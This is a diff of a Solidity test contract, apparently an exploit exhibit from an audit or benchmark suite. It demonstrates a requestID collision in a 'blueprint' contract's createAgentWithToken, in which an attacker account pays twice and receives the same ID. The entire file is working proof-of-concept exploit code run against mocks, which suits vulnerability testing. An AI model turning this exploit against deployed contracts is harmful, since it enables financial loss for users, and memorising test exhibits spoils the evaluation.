@@ -1,44 +1,49 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
 
 contract Exploit_185_L05_r1 is ExhibitHarness {
+    function _setupPayment() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+    }
+
     function exploit() internal override {
+        _setupPayment();
+        address attacker = address(0xBEEF);
+        _victim(attacker);
+        _attacker(attacker);
         _impact("token_decimals", 18);
-        _impact("cond_victim_signature", 1);
         _impact("cond_specific_timing", 1);
 
-        uint256 pk = 0xA11CE;
-        bytes32 p1 = bytes32(uint256(1));
-        bytes32 p2 = bytes32(uint256(2));
-        string memory rec = "rec";
+        mockToken.mint(attacker, 1000e18);
+        vm.prank(attacker);
+        mockToken.approve(address(blueprint), type(uint256).max);
 
-        bytes memory sig1 = _sign(pk, p1, rec, "u1");
-        bytes memory sig2 = _sign(pk, p2, rec, "u2");
+        bytes32 pid = keccak256("project1");
+        string memory proposal = "proposal";
+        string memory url1 = "https://a";
+        string memory url2 = "https://b";
 
-        vm.startPrank(address(0xBEEF));
-        bytes32 r1 = blueprint.createProjectIDAndProposalRequestWithSig(p1, rec, "u1", sig1);
-        bytes32 r2 = blueprint.createProjectIDAndProposalRequestWithSig(p2, rec, "u2", sig2);
-        vm.stopPrank();
+        vm.prank(attacker);
+        bytes32 req1 = blueprint.createAgentWithToken(pid, proposal, address(0), url1, address(mockToken));
+        assertTrue(req1 != bytes32(0), "first call failed");
 
-        assertEq(r1, r2, "requestID collision");
-        _assertProjectProposal(p1, r1);
-        _assertProjectProposal(p2, r2);
-    }
+        vm.prank(attacker);
+        (bool ok, bytes memory ret) = address(blueprint).call(
+            abi.encodeWithSignature(
+                "createAgentWithToken(bytes32,string,address,string,address)",
+                pid,
+                proposal,
+                address(0),
+                url2,
+                address(mockToken)
+            )
+        );
+        assertTrue(ok, "second call should succeed for collision");
 
-    function _sign(uint256 pk, bytes32 pid, string memory rec, string memory url)
-        private
-        view
-        returns (bytes memory)
-    {
-        bytes32 digest = blueprint.getRequestProposalDigest(pid, rec, url);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
-        return abi.encodePacked(r, s, v);
-    }
-
-    function _assertProjectProposal(bytes32 pid, bytes32 expected) private view {
-        (, bytes32 prop, ) = blueprint.getProjectInfo(pid);
-        assertEq(prop, expected, "project proposal mismatch");
+        bytes32 req2 = abi.decode(ret, (bytes32));
+        assertEq(req1, req2, "requestID should collide");
+        assertEq(mockToken.balanceOf(attacker), 1000e18 - 200e18, "attacker should have paid twice");
     }
 }
